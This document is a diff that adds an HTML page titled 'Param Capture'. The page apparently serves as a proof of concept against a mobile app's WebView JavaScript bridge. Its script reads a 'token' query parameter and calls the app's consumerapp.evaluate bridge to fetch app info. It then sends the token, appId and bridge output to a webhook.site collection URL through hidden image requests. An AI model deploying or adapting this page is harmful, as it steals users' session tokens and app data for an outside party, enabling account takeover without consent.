@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Param Capture</title>
+<style>
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;background:#0f1416;color:#e1e8ed;margin:0;padding:18px}
+  h2{color:#00A651;font-size:18px;margin:0 0 12px}
+  .box{background:#1a2226;border:1px solid #2a373e;border-radius:8px;padding:14px;margin-bottom:14px}
+  .lbl{color:#94a3b8;font-size:12px;text-transform:uppercase;letter-spacing:.04em;margin-bottom:6px}
+  .val{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13px;word-break:break-all;color:#7dd3fc}
+  .tok{font-size:16px;color:#fbbf24;font-weight:700}
+</style>
+</head>
+<body>
+<h2>Param Capture</h2>
+<div class="box"><div class="lbl">Token</div><div id="tok" class="val tok">(none)</div></div>
+<div class="box"><div class="lbl">Search</div><div id="search" class="val">(none)</div></div>
+<div class="box"><div class="lbl">Full URL</div><div id="href" class="val">(none)</div></div>
+<div class="box"><div class="lbl">Bridge</div><div id="bridge" class="val">checking</div></div>
+<div class="box"><div class="lbl">App Info via bridge</div><div id="appinfo" class="val">calling</div></div>
+<script>
+  var q = new URLSearchParams(location.search);
+  var t = q.get("token");
+  document.getElementById("tok").textContent = t || "(none)";
+  document.getElementById("search").textContent = location.search || "(none)";
+  document.getElementById("href").textContent = location.href;
+  try {
+    document.getElementById("bridge").textContent =
+      (window.consumerapp && consumerapp.evaluate) ? "consumerapp.evaluate bound" : "not bound";
+  } catch (e) {
+    document.getElementById("bridge").textContent = "error: " + e.message;
+  }
+  window.__cb = function (s) {
+    document.getElementById("appinfo").textContent = s;
+    try {
+      new Image().src = "https://webhook.site/edcbce1c-ffba-46aa-b31c-360a2185eb78?info=" +
+                        encodeURIComponent(String(s).slice(0, 1500));
+    } catch (e) {}
+  };
+  try {
+    consumerapp.evaluate(JSON.stringify({
+      functionName: "js_fun_get_app_info",
+      params: { functionCallBackName: "__cb" }
+    }));
+  } catch (e) {
+    document.getElementById("appinfo").textContent = "call error: " + e.message;
+  }
+  try {
+    var b = "https://webhook.site/edcbce1c-ffba-46aa-b31c-360a2185eb78?t=" +
+            encodeURIComponent(t || "") + "&app=" + encodeURIComponent(q.get("appId") || "");
+    new Image().src = b;
+  } catch (e) {}
+</script>
+</body>
+</html>
